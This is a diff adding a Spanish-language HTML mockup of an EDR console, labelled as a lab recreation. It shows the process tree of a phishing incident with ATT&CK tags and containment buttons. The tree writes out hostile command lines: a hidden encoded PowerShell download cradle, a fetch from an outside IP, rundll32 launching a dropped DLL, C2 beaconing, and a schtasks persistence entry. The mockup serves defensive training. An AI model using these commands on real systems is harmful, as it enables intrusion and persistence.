@@ -1,0 +1,20 @@
+<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=1280,height=490"><link rel="stylesheet" href="_base.css">
+<style>.side{background:#14213d}.side a.on{background:#1f3a68;border-left:3px solid #22d3ee}
+.tree{background:#fff;border-radius:8px;box-shadow:0 1px 3px rgba(0,0,0,.08);padding:14px 18px;font-size:13.5px;font-family:Consolas,"DejaVu Sans Mono",monospace}
+.n{padding:6px 10px;border-radius:6px;margin:4px 0;display:flex;justify-content:space-between;align-items:center}.n.bad{background:#fee2e2;border:1px solid #fca5a5}.n.sus{background:#fef3c7;border:1px solid #fcd34d}.n.ok{background:#f1f5f9}
+.tag{font-family:"Segoe UI",Roboto,sans-serif;font-size:11.5px;padding:2px 8px;border-radius:10px;background:#0f172a;color:#fff;margin-left:6px}
+.act{display:flex;gap:10px;margin-top:12px}.act span{background:#0f172a;color:#fff;border-radius:6px;padding:7px 14px;font-size:13px}.act span.p{background:#b91c1c}</style></head><body>
+<div class="win"><div class="bar"><span class="dot r"></span><span class="dot y"></span><span class="dot g"></span><div class="url"><b>🔒</b>https://edr.empresa.local/incidentes/INC-0412/arbol</div></div>
+<div class="app"><div class="side"><div class="logo">🛡️ EDR · Consola</div><a>Panel</a><a class="on">Incidentes</a><a>Equipos</a><a>Hunting</a><a>Respuesta</a><a>Políticas</a><a>Exclusiones</a></div>
+<div class="main"><h1>INC-0412 · WS01 · Árbol de procesos</h1>
+<div class="tree">
+<div class="n ok" style="margin-left:0">explorer.exe <span>agarcia · 08:01:12</span></div>
+<div class="n ok" style="margin-left:28px">└─ OUTLOOK.EXE <span>08:02:40</span></div>
+<div class="n sus" style="margin-left:56px">└─ WINWORD.EXE "C:\Users\agarcia\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\Factura_0412.docm" <span><span class="tag">macro</span></span></div>
+<div class="n bad" style="margin-left:84px">└─ powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi… <span><span class="tag">T1059.001</span><span class="tag">AMSI: IEX DownloadString</span></span></div>
+<div class="n bad" style="margin-left:112px">├─ 🌐 conexión → 203.0.113.77:80  GET /a <span><span class="tag">T1105</span></span></div>
+<div class="n bad" style="margin-left:112px">├─ rundll32.exe C:\Users\Public\upd.dll,Start <span><span class="tag">T1218.011</span></span></div>
+<div class="n bad" style="margin-left:140px">└─ 🌐 conexión TLS → update-cdn-check.com:443 (cada 60 s) <span><span class="tag">C2</span><span class="tag">T1071.001</span></span></div>
+<div class="n bad" style="margin-left:112px">└─ schtasks.exe /create /tn "\Microsoft\OneDriveSync" /tr "rundll32 C:\Users\Public\upd.dll,Start" /sc onlogon <span><span class="tag">T1053.005</span></span></div>
+<div class="act"><span class="p">⛔ Aislar equipo</span><span>☠ Matar árbol</span><span>🗄 Cuarentena upd.dll</span><span>🚫 Bloquear hash en la organización</span><span>⌨ Live response</span></div>
+</div></div></div></div><div class="note">Recreación ilustrativa · laboratorio</div></body></html>
